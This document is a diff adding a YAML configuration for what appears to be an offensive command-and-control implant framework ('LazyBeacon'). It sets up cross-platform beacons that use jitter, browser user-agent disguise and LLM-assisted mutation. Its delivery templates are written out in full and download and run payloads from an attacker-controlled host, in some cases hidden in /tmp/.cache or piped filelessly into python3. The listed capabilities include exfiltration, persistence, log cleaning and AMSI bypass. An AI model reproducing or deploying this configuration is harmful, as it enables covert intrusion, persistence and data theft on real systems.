@@ -1,0 +1,215 @@
+version: 1
+protocol:
+  id: lazybeacon/2
+  version: 2
+  mode: hybrid_pq
+  kem: X25519+ML-KEM-768
+  cipher: AES-256-GCM
+  transcript_hash: SHA-256
+  allow_legacy_fallback: false
+  replay_window: 1024
+defaults:
+  enabled: true
+  protocol: hybrid_pq
+  transport: https
+  route: /
+  sleep_sec: 6
+  jitter_pct_min: 30
+  jitter_pct_max: 60
+  max_retries: 3
+  request_timeout_sec: 30
+  user_agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+  stage_max_bytes: 67108864
+  auto_loop:
+    enabled: true
+    rounds: 6
+    require_full_itinerary: true
+  mutation:
+    enabled: true
+    recipes_dir: config/beacon_mutations
+    allow_llm: true
+beacons:
+  go_linux:
+    enabled: true
+    family: go
+    platform: linux
+    os: linux
+    builder:
+      kind: go
+      source: sessions/implant/implant_crypt.go
+      loader: loader_linux.go
+      goos: linux
+      goarch: amd64
+      cgo: 1
+      compiler: gcc
+      output: "{client_id}"
+    delivery:
+      kind: direct
+      template: "curl -fsS https://{lhost}:{c2_port}/s/{binary} -o /tmp/.cache && chmod +x /tmp/.cache && /tmp/.cache"
+    mutation:
+      target: beacon
+      recipe: windows_lab_baseline
+      note: Go family uses the unified LazyBeacon v2 envelope and per-build nonce/jitter.
+    supported_protocols: [hybrid_pq]
+    capabilities: [shell, discover, portscan, softenum, netconfig, exfil, download, upload, shellcode, socks, persist, cleanlogs]
+  go_windows:
+    enabled: true
+    family: go
+    platform: windows
+    os: windows
+    builder:
+      kind: go
+      source: sessions/implant/implant_crypt.go
+      loader: loader_windows.go
+      goos: windows
+      goarch: amd64
+      cgo: 1
+      compiler: x86_64-w64-mingw32-gcc
+      output: "{client_id}.exe"
+    delivery:
+      kind: powershell
+      template: "powershell -nop -c \"curl.exe -s -o %TEMP%/{binary} https://{lhost}:{c2_port}/s/{binary}; Start-Process (Join-Path $env:TEMP '{binary}')\""
+    mutation:
+      target: beacon
+      recipe: windows_lab_baseline
+    supported_protocols: [hybrid_pq]
+    capabilities: [shell, discover, portscan, softenum, netconfig, exfil, download, upload, shellcode, amsi, persist, cleanlogs]
+  go_macos:
+    enabled: true
+    family: go
+    platform: macos
+    os: darwin
+    builder:
+      kind: go
+      source: sessions/implant/implant_crypt.go
+      loader: loader_darwin.go
+      goos: darwin
+      goarch: arm64
+      cgo: 0
+      compiler: ""
+      output: "{client_id}"
+    delivery:
+      kind: direct
+      template: "curl -fsS https://{lhost}:{c2_port}/s/{binary} -o /tmp/.cache && chmod +x /tmp/.cache && /tmp/.cache"
+    mutation:
+      target: beacon
+      recipe: windows_lab_baseline
+    supported_protocols: [hybrid_pq]
+    capabilities: [shell, discover, portscan, softenum, netconfig, exfil, download, upload, shellcode, socks, persist, cleanlogs]
+  beacon_windows:
+    enabled: true
+    family: beacon
+    platform: windows
+    os: windows
+    builder:
+      kind: c_beacon
+      addon: beacon
+      source: external/.exploit/beacon
+      target: windows
+      artifact: beacon.exe
+      output: beacon.exe
+    delivery:
+      kind: compressloader
+      chain: apt_compressloader_beacon
+      template: "powershell -nop -c \"curl.exe -s -o %TEMP%/stub.exe https://{lhost}:{c2_port}/s/stub.exe; Start-Process (Join-Path $env:TEMP 'stub.exe')\""
+    mutation:
+      target: beacon
+      recipe: windows_lab_baseline
+    supported_protocols: [hybrid_pq]
+    capabilities: [shell, discover, portscan, softenum, netconfig, exfil, download, upload, shellcode, amsi, persist, cleanlogs, bof]
+  blacksandbeacon_linux:
+    enabled: true
+    family: blacksandbeacon
+    platform: linux
+    os: linux
+    builder:
+      kind: c_elf
+      addon: blacksandbeacon
+      source: external/.exploit/blacksandbeacon
+      target: beacon
+      artifact: build/beacon
+      output: blacksandbeacon
+    delivery:
+      kind: fileless
+      chain: apt_linux_blacksandbeacon
+      template: "echo {stage_payload_b64} | base64 -d | BSB_STAGE_URL='https://{lhost}:{c2_port}' BSB_STAGE_TOKEN='{stage_token}' BSB_STAGE_INSECURE_TLS=1 python3 -"
+    mutation:
+      target: blacksandbeacon
+      recipe: blacksandbeacon_bw_baseline
+    supported_protocols: [hybrid_pq]
+    capabilities: [shell, bof, discover, portscan, softenum, netconfig, exfil, upload, download, socks, persist, cleanlogs]
+  compressloader_windows:
+    enabled: true
+    family: compressloader
+    platform: windows
+    os: windows
+    builder:
+      kind: compressloader
+      addon: beacon
+      source: external/.exploit/CompressLoader
+      target: loader4.exe
+      artifact: loader4.exe
+      output: loader4.exe
+      stage: payload.bin
+    delivery:
+      kind: two_stage
+      chain: apt_compressloader_beacon
+      template: "loader4.exe {lhost} {http_port} /s/payload.bin 2"
+    mutation:
+      target: beacon
+      recipe: windows_lab_baseline
+    supported_protocols: [hybrid_pq]
+    capabilities: [shell, discover, portscan, softenum, netconfig, exfil, download, upload, shellcode, amsi, persist, cleanlogs, bof]
+  blacksandbeacon_fileless_linux:
+    enabled: true
+    family: fileless
+    platform: linux
+    os: linux
+    builder:
+      kind: fileless
+      addon: blacksandbeacon
+      source: external/.exploit/blacksandbeacon
+      target: beacon
+      artifact: build/beacon
+      output: blacksandbeacon
+    delivery:
+      kind: memfd
+      chain: apt_linux_blacksandbeacon
+      template: "echo {stage_payload_b64} | base64 -d | BSB_STAGE_URL='https://{lhost}:{c2_port}' BSB_STAGE_TOKEN='{stage_token}' BSB_STAGE_INSECURE_TLS=1 python3 -"
+    mutation:
+      target: blacksandbeacon
+      recipe: blacksandbeacon_bw_low_noise
+    supported_protocols: [hybrid_pq]
+    capabilities: [shell, bof, discover, portscan, softenum, netconfig, exfil, upload, download, socks, persist, cleanlogs]
+  blackzincbeacon:
+    enabled: false
+    family: blackzincbeacon
+    platform: android
+    os: android
+    builder:
+      kind: future
+      note: Placeholder for the Android implant; protocol and mutation contract already unified.
+    delivery:
+      kind: future
+      template: ""
+    mutation:
+      target: future
+      recipe: ""
+    supported_protocols: [hybrid_pq]
+    capabilities: [shell, discover, upload, download]
+  black_serpentine_beacon:
+    enabled: false
+    family: black_serpentine_beacon
+    platform: arm
+    os: linux
+    builder:
+      kind: future
+      note: Placeholder for the ARM implant; protocol and mutation contract already unified.
+    delivery:
+      kind: future
+      template: ""
+    mutation:
+      target: future
+      recipe: ""
+    supported_protocols: [hybrid_pq]
+    capabilities: [shell, discover, upload, download]
